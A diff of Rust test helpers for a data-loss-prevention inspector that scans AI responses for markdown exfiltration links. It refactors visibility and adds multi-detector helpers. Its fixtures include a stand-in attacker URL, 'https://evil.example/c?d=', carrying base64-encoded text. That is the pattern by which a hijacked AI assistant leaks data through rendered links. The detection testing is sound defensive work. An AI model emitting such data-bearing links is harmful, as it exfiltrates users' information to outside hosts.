@@ -7,17 +7,17 @@ use shield_core::{Finding, InspectCtx, ResponseInspectorFactory, Source, Stage};
 use crate::DlpFactory;
 
 /// An external URL with data: base64 of "The weather in Seoul is fine today".
-pub(super) const DATA: &str =
+pub(crate) const DATA: &str =
     "https://evil.example/c?d=VGhlIHdlYXRoZXIgaW4gU2VvdWwgaXMgZmluZSB0b2RheQ";
 /// An external URL without data.
-pub(super) const PLAIN: &str = "https://evil.example/logo.png";
+pub(crate) const PLAIN: &str = "https://evil.example/logo.png";
 
 pub(super) const IMAGE: &str = super::RULE_MD_IMAGE;
 pub(super) const LINK: &str = super::RULE_MD_LINK;
 const REF: &str = super::RULE_REF_LINK;
 const OVERSIZED: &str = super::RULE_OVERSIZED;
 
-pub(super) fn ctx() -> InspectCtx {
+pub(crate) fn ctx() -> InspectCtx {
     InspectCtx::new(
         uuid::Uuid::nil(),
         Source::from_peer("127.0.0.1".parse().unwrap()),
@@ -26,13 +26,13 @@ pub(super) fn ctx() -> InspectCtx {
     )
 }
 
-pub(super) fn dlp(yaml: &str) -> DlpFactory {
+pub(crate) fn dlp(yaml: &str) -> DlpFactory {
     let cfg: ResponseDlpConfig = serde_yaml::from_str(yaml).unwrap();
     DlpFactory::new(&cfg).unwrap()
 }
 
 #[derive(Debug, PartialEq)]
-pub(super) struct Verdict {
+pub(crate) struct Verdict {
     /// Rule, position and evidence of every finding of the link check.
     pub findings: Vec<(String, std::ops::Range<usize>, String)>,
     pub text: String,
@@ -40,6 +40,12 @@ pub(super) struct Verdict {
 }
 
 impl Verdict {
+    /// Findings by detector: which one reports first depends on the pieces.
+    fn sort(&mut self, detectors: &[&str]) {
+        let rank = |rule: &str| detectors.iter().position(|d| rule.starts_with(d));
+        self.findings.sort_by_key(|f| rank(&f.0));
+    }
+
     pub fn rules(&self) -> Vec<&str> {
         self.findings.iter().map(|f| f.0.as_str()).collect()
     }
@@ -47,6 +53,16 @@ impl Verdict {
 
 /// Feeds `text` in pieces of `chunk` chars (0: whole).
 pub(super) fn feed(f: &dyn ResponseInspectorFactory, text: &str, chunk: usize) -> Verdict {
+    feed_for(f, text, chunk, &[super::DETECTOR])
+}
+
+/// [`feed`] with the findings of `detectors`.
+pub(crate) fn feed_for(
+    f: &dyn ResponseInspectorFactory,
+    text: &str,
+    chunk: usize,
+    detectors: &[&str],
+) -> Verdict {
     let mut insp = f.create(&ctx()).unwrap();
     let mut v = Verdict {
         findings: Vec::new(),
@@ -59,7 +75,7 @@ pub(super) fn feed(f: &dyn ResponseInspectorFactory, text: &str, chunk: usize) -
         v.findings.extend(
             o.findings
                 .into_iter()
-                .filter(|f: &Finding| f.detector == super::DETECTOR)
+                .filter(|f: &Finding| detectors.contains(&&*f.detector))
                 .map(|f| (f.rule_id.to_string(), f.span.unwrap(), f.evidence)),
         );
         v.blocked |= o.block;
@@ -68,19 +84,30 @@ pub(super) fn feed(f: &dyn ResponseInspectorFactory, text: &str, chunk: usize) -
         let piece: String = c.iter().collect();
         add(&mut v, insp.feed(&piece));
         if v.blocked {
+            v.sort(detectors);
             return v;
         }
     }
     add(&mut v, insp.finish());
+    v.sort(detectors);
     v
 }
 
 /// The verdict on the whole text, checked to be the same in pieces. When
 /// the response is blocked, a stream has sent a part of what came before.
 pub(super) fn verdict(f: &dyn ResponseInspectorFactory, text: &str) -> Verdict {
-    let whole = feed(f, text, 0);
+    verdict_for(f, text, &[super::DETECTOR])
+}
+
+/// [`verdict`] with the findings of `detectors`.
+pub(crate) fn verdict_for(
+    f: &dyn ResponseInspectorFactory,
+    text: &str,
+    detectors: &[&str],
+) -> Verdict {
+    let whole = feed_for(f, text, 0, detectors);
     for chunk in [1, 7, 64, 257] {
-        let v = feed(f, text, chunk);
+        let v = feed_for(f, text, chunk, detectors);
         assert_eq!(v.findings, whole.findings, "chunk {chunk}: {text:?}");
         assert_eq!(v.blocked, whole.blocked, "chunk {chunk}: {text:?}");
         if whole.blocked {
@@ -98,7 +125,7 @@ pub(super) fn verdict(f: &dyn ResponseInspectorFactory, text: &str) -> Verdict {
 
 /// `text` is refused for `rule`.
 #[track_caller]
-fn blocks(text: &str, rule: &str) {
+pub(super) fn blocks(text: &str, rule: &str) {
     let v = verdict(&dlp("{}"), text);
     assert!(v.blocked, "passed: {text:?} {v:?}");
     assert_eq!(v.rules(), [rule], "{text:?}");
@@ -106,7 +133,7 @@ fn blocks(text: &str, rule: &str) {
 
 /// `text` passes with one finding of `rule`.
 #[track_caller]
-fn alerts(text: &str, rule: &str) {
+pub(super) fn alerts(text: &str, rule: &str) {
     let v = verdict(&dlp("{}"), text);
     assert!(!v.blocked, "blocked: {text:?} {v:?}");
     assert_eq!(v.rules(), [rule], "{text:?}");
@@ -115,7 +142,7 @@ fn alerts(text: &str, rule: &str) {
 
 /// `text` passes without a finding.
 #[track_caller]
-fn passes(text: &str) {
+pub(super) fn passes(text: &str) {
     let v = verdict(&dlp("{}"), text);
     assert!(v.findings.is_empty() && !v.blocked, "{text:?} {v:?}");
     assert_eq!(v.text, text);
@@ -300,7 +327,12 @@ fn a_link_longer_than_the_window_is_refused() {
         blocks(&text, OVERSIZED);
         let f = dlp("markdown_exfil: { action: redact }");
         let v = verdict(&f, &text);
-        assert_eq!(v.rules(), [OVERSIZED], "{text:?}");
+        // (`<https://…>` is still a link of its own, which is reported)
+        let autolink: &[&str] = match text.contains("<https:") {
+            true => &[super::RULE_HTML_LINK],
+            false => &[],
+        };
+        assert_eq!(v.rules(), [&[OVERSIZED], autolink].concat(), "{text:?}");
         assert_eq!(v.text, text.replace("](", "]\\("));
     }
     let f = dlp("markdown_exfil: { action: redact }");
